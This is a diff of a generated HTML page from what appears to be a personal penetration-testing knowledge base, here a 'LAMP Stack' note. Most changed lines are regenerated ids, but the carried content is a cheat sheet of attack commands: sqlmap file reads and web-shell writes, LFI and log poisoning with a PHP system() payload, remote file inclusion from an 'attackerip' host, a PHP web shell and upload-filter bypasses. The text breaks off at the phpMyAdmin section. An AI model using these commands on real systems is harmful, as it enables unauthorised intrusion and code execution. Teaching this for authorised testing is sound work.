@@ -3,11 +3,11 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-07-30 Thu 22:26 -->
+<!-- 2026-08-07 Fri 15:48 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>LAMP Stack</title>
-<meta name="author" content="Gregory Hugaerts" />
+<meta name="author" content="termux" />
 <meta name="generator" content="Org Mode" />
 <link rel="stylesheet" href="style.css" type="text/css"/>
 <style type='text/css'>
@@ -860,24 +860,6 @@ pre {
 </head>
 <body>
 <div id="preamble" class="status">
-<div id='generated-header' class='generated'><header>
- <nav>
-<a class='nav-title'href='/index.html' >
-Gregory Hugaerts
-</a>
-<input id='nav-toggle-top' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-top'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-<li class='nav-item'>
-<a class='nav-link' href='/index.html'>
-Knowledge Base</a>
-</li>
-</ul>
-<div class='separator'></div>
-</nav>
-</header>
-</div>
 <div id='view-controls'><div id='toggle-mode' title='Mode'>&#9788;</div><div id='goto-top' title='Top'>&#8963;</div><div id='toggle-toc' title='Contents'>&#9776;</div></div>
 </div>
 <div id="content" class="content">
@@ -886,24 +868,24 @@ Knowledge Base</a>
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org739795d">Components</a></li>
-<li><a href="#org2372939">Architecture</a></li>
-<li><a href="#org9a180c9">Attack Surface</a>
+<li><a href="#orgaa6061d">Components</a></li>
+<li><a href="#org4a55195">Architecture</a></li>
+<li><a href="#org042569a">Attack Surface</a>
 <ul>
-<li><a href="#org8d5dab7">SQL Injection</a></li>
-<li><a href="#orgad64a67">File Inclusion — LFI and RFI</a></li>
-<li><a href="#org6395ba1">Remote File Inclusion</a></li>
-<li><a href="#orgb594a1b">PHP Web Shells</a></li>
-<li><a href="#orgb157353">File Upload Bypass</a></li>
-<li><a href="#orgc4310a9">Apache Misconfigurations</a></li>
-<li><a href="#orgbb68435">PHP Configuration Issues</a></li>
-<li><a href="#orge015987">XSS</a></li>
-<li><a href="#org0401b61">phpMyAdmin</a></li>
-<li><a href="#org57c77ca">WordPress and Common CMS</a></li>
+<li><a href="#org02a60c1">SQL Injection</a></li>
+<li><a href="#org2c8fa87">File Inclusion — LFI and RFI</a></li>
+<li><a href="#org1331a95">Remote File Inclusion</a></li>
+<li><a href="#orgcf29404">PHP Web Shells</a></li>
+<li><a href="#orgd62a30c">File Upload Bypass</a></li>
+<li><a href="#orgd18dd0c">Apache Misconfigurations</a></li>
+<li><a href="#orgfca0298">PHP Configuration Issues</a></li>
+<li><a href="#org00b7e7d">XSS</a></li>
+<li><a href="#org9552ab1">phpMyAdmin</a></li>
+<li><a href="#org50c67ad">WordPress and Common CMS</a></li>
 </ul>
 </li>
-<li><a href="#org0888f51">Enumeration Tips</a></li>
-<li><a href="#orga4f5877">Tips</a></li>
+<li><a href="#org0e523f5">Enumeration Tips</a></li>
+<li><a href="#orgf871efd">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -922,9 +904,9 @@ Related: <a href="20260611T064753--web-application-testing-methodology__cybersec
          <a href="20260207T065314--cross-site-scripting__cybersecurity_technique.html">XSS</a>
          <a href="20260213T071848==csrf--cross-site-request-forgery__cybersecurity_technique.html">CSRF</a>
 </p>
-<div id="outline-container-org739795d" class="outline-2">
-<h2 id="org739795d">Components</h2>
-<div class="outline-text-2" id="text-org739795d">
+<div id="outline-container-orgaa6061d" class="outline-2">
+<h2 id="orgaa6061d">Components</h2>
+<div class="outline-text-2" id="text-orgaa6061d">
 <table border="2" cellspacing="0" cellpadding="6" rules="groups" frame="hsides">
 
 
@@ -970,10 +952,10 @@ Related: <a href="20260611T064753--web-application-testing-methodology__cybersec
 </table>
 </div>
 </div>
-<div id="outline-container-org2372939" class="outline-2">
-<h2 id="org2372939">Architecture</h2>
-<div class="outline-text-2" id="text-org2372939">
-<pre class="example" id="org527e5c6">
+<div id="outline-container-org4a55195" class="outline-2">
+<h2 id="org4a55195">Architecture</h2>
+<div class="outline-text-2" id="text-org4a55195">
+<pre class="example" id="orgc862926">
 Browser → Apache → PHP → MySQL
 </pre>
 
@@ -986,24 +968,24 @@ per-directory <code>.htaccess</code> files.
 </p>
 </div>
 </div>
-<div id="outline-container-org9a180c9" class="outline-2">
-<h2 id="org9a180c9">Attack Surface</h2>
-<div class="outline-text-2" id="text-org9a180c9">
+<div id="outline-container-org042569a" class="outline-2">
+<h2 id="org042569a">Attack Surface</h2>
+<div class="outline-text-2" id="text-org042569a">
 </div>
-<div id="outline-container-org8d5dab7" class="outline-3">
-<h3 id="org8d5dab7">SQL Injection</h3>
-<div class="outline-text-3" id="text-org8d5dab7">
+<div id="outline-container-org02a60c1" class="outline-3">
+<h3 id="org02a60c1">SQL Injection</h3>
+<div class="outline-text-3" id="text-org02a60c1">
 <p>
 PHP applications frequently concatenate user input directly into
 MySQL queries, making SQLi extremely common in LAMP applications.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_451401abb1184635a6c72a93174999b6>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_36516bffa7ff4f688552e98fbd5777d9>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_451401abb1184635a6c72a93174999b6=document.querySelector('button[name=btn_451401abb1184635a6c72a93174999b6]');
-copyBtnbtn_451401abb1184635a6c72a93174999b6.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Test manually\ncurl \"http://$IP/page.php?id=1'\"\n\n# Automated\nsqlmap -u \"http://$IP/page.php?id=1\" --dbs\n`);copyBtnbtn_451401abb1184635a6c72a93174999b6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_451401abb1184635a6c72a93174999b6.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_36516bffa7ff4f688552e98fbd5777d9=document.querySelector('button[name=btn_36516bffa7ff4f688552e98fbd5777d9]');
+copyBtnbtn_36516bffa7ff4f688552e98fbd5777d9.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Test manually\ncurl \"http://$IP/page.php?id=1'\"\n\n# Automated\nsqlmap -u \"http://$IP/page.php?id=1\" --dbs\n`);copyBtnbtn_36516bffa7ff4f688552e98fbd5777d9.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_36516bffa7ff4f688552e98fbd5777d9.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1021,11 +1003,11 @@ write:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_bbcc36c031c843e997cedb61da017598>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_7cb8a23aea634e0da424efff1e6f268a>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_bbcc36c031c843e997cedb61da017598=document.querySelector('button[name=btn_bbcc36c031c843e997cedb61da017598]');
-copyBtnbtn_bbcc36c031c843e997cedb61da017598.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Read a file via SQLi\nsqlmap -u \"http://$IP/page.php?id=1\" \\\n  --file-read=\"/etc/passwd\"\n\n# Write a web shell via SQLi (requires FILE privilege and writable path)\nsqlmap -u \"http://$IP/page.php?id=1\" \\\n  --file-write=\"shell.php\" \\\n  --file-dest=\"/var/www/html/shell.php\"\n`);copyBtnbtn_bbcc36c031c843e997cedb61da017598.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_bbcc36c031c843e997cedb61da017598.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_7cb8a23aea634e0da424efff1e6f268a=document.querySelector('button[name=btn_7cb8a23aea634e0da424efff1e6f268a]');
+copyBtnbtn_7cb8a23aea634e0da424efff1e6f268a.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Read a file via SQLi\nsqlmap -u \"http://$IP/page.php?id=1\" \\\n  --file-read=\"/etc/passwd\"\n\n# Write a web shell via SQLi (requires FILE privilege and writable path)\nsqlmap -u \"http://$IP/page.php?id=1\" \\\n  --file-write=\"shell.php\" \\\n  --file-dest=\"/var/www/html/shell.php\"\n`);copyBtnbtn_7cb8a23aea634e0da424efff1e6f268a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_7cb8a23aea634e0da424efff1e6f268a.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1045,9 +1027,9 @@ See <a href="20260206T060728--sql-injection__cybersecurity_technique.html">SQL I
 </p>
 </div>
 </div>
-<div id="outline-container-orgad64a67" class="outline-3">
-<h3 id="orgad64a67">File Inclusion — LFI and RFI</h3>
-<div class="outline-text-3" id="text-orgad64a67">
+<div id="outline-container-org2c8fa87" class="outline-3">
+<h3 id="org2c8fa87">File Inclusion — LFI and RFI</h3>
+<div class="outline-text-3" id="text-org2c8fa87">
 <p>
 PHP's <code>include()</code>, <code>require()</code>, <code>include_once()</code> and
 <code>require_once()</code> are vulnerable when user input controls the
@@ -1055,11 +1037,11 @@ file path. This is one of the most common LAMP vulnerabilities.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_4cd8cd00b13c4a55b7c85928f851e8d3>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ffccfb3194c24fff93f6a937d10bab93>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_4cd8cd00b13c4a55b7c85928f851e8d3=document.querySelector('button[name=btn_4cd8cd00b13c4a55b7c85928f851e8d3]');
-copyBtnbtn_4cd8cd00b13c4a55b7c85928f851e8d3.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Basic LFI\ncurl \"http://$IP/page.php?file=../../../../etc/passwd\"\n\n# PHP filter wrapper — read PHP source as base64\ncurl \"http://$IP/page.php?file=php://filter/convert.base64-encode/resource=config.php\"\n\n# Log poisoning via LFI — inject PHP into Apache access log then include it\ncurl -A \"<?php system(\\$_GET['cmd']); ?>\" http://$IP/\ncurl \"http://$IP/page.php?file=../../../../var/log/apache2/access.log&cmd=id\"\n`);copyBtnbtn_4cd8cd00b13c4a55b7c85928f851e8d3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_4cd8cd00b13c4a55b7c85928f851e8d3.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_ffccfb3194c24fff93f6a937d10bab93=document.querySelector('button[name=btn_ffccfb3194c24fff93f6a937d10bab93]');
+copyBtnbtn_ffccfb3194c24fff93f6a937d10bab93.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Basic LFI\ncurl \"http://$IP/page.php?file=../../../../etc/passwd\"\n\n# PHP filter wrapper — read PHP source as base64\ncurl \"http://$IP/page.php?file=php://filter/convert.base64-encode/resource=config.php\"\n\n# Log poisoning via LFI — inject PHP into Apache access log then include it\ncurl -A \"<?php system(\\$_GET['cmd']); ?>\" http://$IP/\ncurl \"http://$IP/page.php?file=../../../../var/log/apache2/access.log&cmd=id\"\n`);copyBtnbtn_ffccfb3194c24fff93f6a937d10bab93.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ffccfb3194c24fff93f6a937d10bab93.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1136,9 +1118,9 @@ See <a href="20260206T060654--file-inclusion__concept_cybersecurity_technique.ht
 </p>
 </div>
 </div>
-<div id="outline-container-org6395ba1" class="outline-3">
-<h3 id="org6395ba1">Remote File Inclusion</h3>
-<div class="outline-text-3" id="text-org6395ba1">
+<div id="outline-container-org1331a95" class="outline-3">
+<h3 id="org1331a95">Remote File Inclusion</h3>
+<div class="outline-text-3" id="text-org1331a95">
 <p>
 If <code>allow_url_include</code> is enabled in <code>php.ini</code> (rare in modern
 configs but common in older applications), PHP will fetch and
@@ -1146,11 +1128,11 @@ execute remote files:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_41b1731162ff4ce68c733bcd17e2bc0a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c58d4d2c38e54296ae5c69d87271e874>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_41b1731162ff4ce68c733bcd17e2bc0a=document.querySelector('button[name=btn_41b1731162ff4ce68c733bcd17e2bc0a]');
-copyBtnbtn_41b1731162ff4ce68c733bcd17e2bc0a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Host a PHP shell on your attacking machine\necho '<?php system($_GET[\"cmd\"]); ?>' > shell.php\npython3 -m http.server 8080\n\n# Include it remotely\ncurl \"http://$IP/page.php?file=http://attackerip:8080/shell.php&cmd=id\"\n`);copyBtnbtn_41b1731162ff4ce68c733bcd17e2bc0a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_41b1731162ff4ce68c733bcd17e2bc0a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_c58d4d2c38e54296ae5c69d87271e874=document.querySelector('button[name=btn_c58d4d2c38e54296ae5c69d87271e874]');
+copyBtnbtn_c58d4d2c38e54296ae5c69d87271e874.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Host a PHP shell on your attacking machine\necho '<?php system($_GET[\"cmd\"]); ?>' > shell.php\npython3 -m http.server 8080\n\n# Include it remotely\ncurl \"http://$IP/page.php?file=http://attackerip:8080/shell.php&cmd=id\"\n`);copyBtnbtn_c58d4d2c38e54296ae5c69d87271e874.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c58d4d2c38e54296ae5c69d87271e874.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1164,20 +1146,20 @@ python3 -m http.server 8080
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgb594a1b" class="outline-3">
-<h3 id="orgb594a1b">PHP Web Shells</h3>
-<div class="outline-text-3" id="text-orgb594a1b">
+<div id="outline-container-orgcf29404" class="outline-3">
+<h3 id="orgcf29404">PHP Web Shells</h3>
+<div class="outline-text-3" id="text-orgcf29404">
 <p>
 If file upload or SQLi leads to writing a PHP file to a
 web-accessible path, a web shell gives code execution:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_9dbb3447012c419fa0c9fc502cc4141d>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_62126cd4f6214b0da9d79520a72e2800>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_9dbb3447012c419fa0c9fc502cc4141d=document.querySelector('button[name=btn_9dbb3447012c419fa0c9fc502cc4141d]');
-copyBtnbtn_9dbb3447012c419fa0c9fc502cc4141d.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Simple web shell\necho '<?php system($_GET[\"cmd\"]); ?>' > shell.php\n\n# Upload via vulnerable form or SQLi file-write\n# Then execute commands\ncurl \"http://$IP/uploads/shell.php?cmd=id\"\ncurl \"http://$IP/uploads/shell.php?cmd=cat+/etc/passwd\"\n`);copyBtnbtn_9dbb3447012c419fa0c9fc502cc4141d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9dbb3447012c419fa0c9fc502cc4141d.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_62126cd4f6214b0da9d79520a72e2800=document.querySelector('button[name=btn_62126cd4f6214b0da9d79520a72e2800]');
+copyBtnbtn_62126cd4f6214b0da9d79520a72e2800.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Simple web shell\necho '<?php system($_GET[\"cmd\"]); ?>' > shell.php\n\n# Upload via vulnerable form or SQLi file-write\n# Then execute commands\ncurl \"http://$IP/uploads/shell.php?cmd=id\"\ncurl \"http://$IP/uploads/shell.php?cmd=cat+/etc/passwd\"\n`);copyBtnbtn_62126cd4f6214b0da9d79520a72e2800.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_62126cd4f6214b0da9d79520a72e2800.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1192,19 +1174,19 @@ curl <span style="color: var(--clr-string); background-color: var(--bg-string);"
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgb157353" class="outline-3">
-<h3 id="orgb157353">File Upload Bypass</h3>
-<div class="outline-text-3" id="text-orgb157353">
+<div id="outline-container-orgd62a30c" class="outline-3">
+<h3 id="orgd62a30c">File Upload Bypass</h3>
+<div class="outline-text-3" id="text-orgd62a30c">
 <p>
 PHP file upload filters are frequently bypassable:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_50c76873f8b34bfab5302b68045b6052>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_cd534e8173f240ada562858cb7f2c4d4>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_50c76873f8b34bfab5302b68045b6052=document.querySelector('button[name=btn_50c76873f8b34bfab5302b68045b6052]');
-copyBtnbtn_50c76873f8b34bfab5302b68045b6052.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Change extension but keep PHP content\nmv shell.php shell.php.jpg\n\n# Double extension\nmv shell.php shell.jpg.php\n\n# Null byte (older PHP versions)\ncurl -F \"file=@shell.php%00.jpg\" http://$IP/upload.php\n\n# Change Content-Type header to image/jpeg\ncurl -X POST http://$IP/upload.php \\\n  -F \"file=@shell.php;type=image/jpeg\"\n`);copyBtnbtn_50c76873f8b34bfab5302b68045b6052.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_50c76873f8b34bfab5302b68045b6052.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_cd534e8173f240ada562858cb7f2c4d4=document.querySelector('button[name=btn_cd534e8173f240ada562858cb7f2c4d4]');
+copyBtnbtn_cd534e8173f240ada562858cb7f2c4d4.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Change extension but keep PHP content\nmv shell.php shell.php.jpg\n\n# Double extension\nmv shell.php shell.jpg.php\n\n# Null byte (older PHP versions)\ncurl -F \"file=@shell.php%00.jpg\" http://$IP/upload.php\n\n# Change Content-Type header to image/jpeg\ncurl -X POST http://$IP/upload.php \\\n  -F \"file=@shell.php;type=image/jpeg\"\n`);copyBtnbtn_cd534e8173f240ada562858cb7f2c4d4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_cd534e8173f240ada562858cb7f2c4d4.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1224,9 +1206,9 @@ let res = copyTextToClipboard(`# Change extension but keep PHP content\nmv shell
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgc4310a9" class="outline-3">
-<h3 id="orgc4310a9">Apache Misconfigurations</h3>
-<div class="outline-text-3" id="text-orgc4310a9">
+<div id="outline-container-orgd18dd0c" class="outline-3">
+<h3 id="orgd18dd0c">Apache Misconfigurations</h3>
+<div class="outline-text-3" id="text-orgd18dd0c">
 <p>
 Apache configuration issues are common attack paths:
 </p>
@@ -1235,11 +1217,11 @@ Apache configuration issues are common attack paths:
 <li><code>.htaccess</code> files may be readable — check directly:</li>
 </ul>
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8f8fb906163f48488a72b563319a2c39>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_17dfcf1e2f0c4815865613788b6d0ff2>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8f8fb906163f48488a72b563319a2c39=document.querySelector('button[name=btn_8f8fb906163f48488a72b563319a2c39]');
-copyBtnbtn_8f8fb906163f48488a72b563319a2c39.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl http://$IP/.htaccess\ncurl http://$IP/.htpasswd\n`);copyBtnbtn_8f8fb906163f48488a72b563319a2c39.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8f8fb906163f48488a72b563319a2c39.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_17dfcf1e2f0c4815865613788b6d0ff2=document.querySelector('button[name=btn_17dfcf1e2f0c4815865613788b6d0ff2]');
+copyBtnbtn_17dfcf1e2f0c4815865613788b6d0ff2.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl http://$IP/.htaccess\ncurl http://$IP/.htpasswd\n`);copyBtnbtn_17dfcf1e2f0c4815865613788b6d0ff2.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_17dfcf1e2f0c4815865613788b6d0ff2.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1252,11 +1234,11 @@ curl http://$<span style="color: var(--clr-variable); background-color: var(--bg
 <li>Directory listing enabled — browse for sensitive files:</li>
 </ul>
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_d2c829498a0e481382b7e8d3a25071a8>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_b80eecc15ee442d592fcc942fbb2a6f0>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_d2c829498a0e481382b7e8d3a25071a8=document.querySelector('button[name=btn_d2c829498a0e481382b7e8d3a25071a8]');
-copyBtnbtn_d2c829498a0e481382b7e8d3a25071a8.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl http://$IP/uploads/\ncurl http://$IP/backup/\n`);copyBtnbtn_d2c829498a0e481382b7e8d3a25071a8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d2c829498a0e481382b7e8d3a25071a8.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_b80eecc15ee442d592fcc942fbb2a6f0=document.querySelector('button[name=btn_b80eecc15ee442d592fcc942fbb2a6f0]');
+copyBtnbtn_b80eecc15ee442d592fcc942fbb2a6f0.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl http://$IP/uploads/\ncurl http://$IP/backup/\n`);copyBtnbtn_b80eecc15ee442d592fcc942fbb2a6f0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b80eecc15ee442d592fcc942fbb2a6f0.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1270,11 +1252,11 @@ curl http://$<span style="color: var(--clr-variable); background-color: var(--bg
 requests and server info:</li>
 </ul>
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_80f39a1d37f44e8492bf664afddc8475>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_2861baaded754ac7b1b5cfdd5092d8a9>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_80f39a1d37f44e8492bf664afddc8475=document.querySelector('button[name=btn_80f39a1d37f44e8492bf664afddc8475]');
-copyBtnbtn_80f39a1d37f44e8492bf664afddc8475.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl http://$IP/server-status\n`);copyBtnbtn_80f39a1d37f44e8492bf664afddc8475.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_80f39a1d37f44e8492bf664afddc8475.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_2861baaded754ac7b1b5cfdd5092d8a9=document.querySelector('button[name=btn_2861baaded754ac7b1b5cfdd5092d8a9]');
+copyBtnbtn_2861baaded754ac7b1b5cfdd5092d8a9.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl http://$IP/server-status\n`);copyBtnbtn_2861baaded754ac7b1b5cfdd5092d8a9.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2861baaded754ac7b1b5cfdd5092d8a9.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1283,9 +1265,9 @@ let res = copyTextToClipboard(`curl http://$IP/server-status\n`);copyBtnbtn_80f3
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgbb68435" class="outline-3">
-<h3 id="orgbb68435">PHP Configuration Issues</h3>
-<div class="outline-text-3" id="text-orgbb68435">
+<div id="outline-container-orgfca0298" class="outline-3">
+<h3 id="orgfca0298">PHP Configuration Issues</h3>
+<div class="outline-text-3" id="text-orgfca0298">
 <p>
 Dangerous <code>php.ini</code> settings worth checking for:
 </p>
@@ -1344,11 +1326,11 @@ Dangerous <code>php.ini</code> settings worth checking for:
 Trigger PHP errors to check <code>display_errors</code>:
 </p>
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_dc7ebf0b75924ca995625a16cffa2202>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_7101864ba3664f80be0fb07647342ce0>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_dc7ebf0b75924ca995625a16cffa2202=document.querySelector('button[name=btn_dc7ebf0b75924ca995625a16cffa2202]');
-copyBtnbtn_dc7ebf0b75924ca995625a16cffa2202.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl \"http://$IP/page.php?id='\"\n`);copyBtnbtn_dc7ebf0b75924ca995625a16cffa2202.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_dc7ebf0b75924ca995625a16cffa2202.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_7101864ba3664f80be0fb07647342ce0=document.querySelector('button[name=btn_7101864ba3664f80be0fb07647342ce0]');
+copyBtnbtn_7101864ba3664f80be0fb07647342ce0.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl \"http://$IP/page.php?id='\"\n`);copyBtnbtn_7101864ba3664f80be0fb07647342ce0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_7101864ba3664f80be0fb07647342ce0.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1357,20 +1339,20 @@ let res = copyTextToClipboard(`curl \"http://$IP/page.php?id='\"\n`);copyBtnbtn_
 </div></div>
 </div>
 </div>
-<div id="outline-container-orge015987" class="outline-3">
-<h3 id="orge015987">XSS</h3>
-<div class="outline-text-3" id="text-orge015987">
+<div id="outline-container-org00b7e7d" class="outline-3">
+<h3 id="org00b7e7d">XSS</h3>
+<div class="outline-text-3" id="text-org00b7e7d">
 <p>
 PHP applications often reflect user input directly into HTML
 without encoding. Test all parameters:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_d111b85132e94b62abc67804dcdf9d65>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_d350a956ca19440c9a6214a09c387a48>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_d111b85132e94b62abc67804dcdf9d65=document.querySelector('button[name=btn_d111b85132e94b62abc67804dcdf9d65]');
-copyBtnbtn_d111b85132e94b62abc67804dcdf9d65.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl \"http://$IP/search.php?q=<script>alert(1)</script>\"\n`);copyBtnbtn_d111b85132e94b62abc67804dcdf9d65.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d111b85132e94b62abc67804dcdf9d65.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_d350a956ca19440c9a6214a09c387a48=document.querySelector('button[name=btn_d350a956ca19440c9a6214a09c387a48]');
+copyBtnbtn_d350a956ca19440c9a6214a09c387a48.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl \"http://$IP/search.php?q=<script>alert(1)</script>\"\n`);copyBtnbtn_d350a956ca19440c9a6214a09c387a48.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d350a956ca19440c9a6214a09c387a48.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1383,20 +1365,20 @@ See <a href="20260207T065314--cross-site-scripting__cybersecurity_technique.html
 </p>
 </div>
 </div>
-<div id="outline-container-org0401b61" class="outline-3">
-<h3 id="org0401b61">phpMyAdmin</h3>
-<div class="outline-text-3" id="text-org0401b61">
+<div id="outline-container-org9552ab1" class="outline-3">
+<h3 id="org9552ab1">phpMyAdmin</h3>
+<div class="outline-text-3" id="text-org9552ab1">
 <p>
 phpMyAdmin is frequently installed alongside LAMP stacks for
 database management and left accessible:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_055930aff6dd4d8e834891466efafddb>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e7fc3ec9db6447c69d9955ebd1fc6a98>&#10697;</button>
 <script type='text/javascript'>
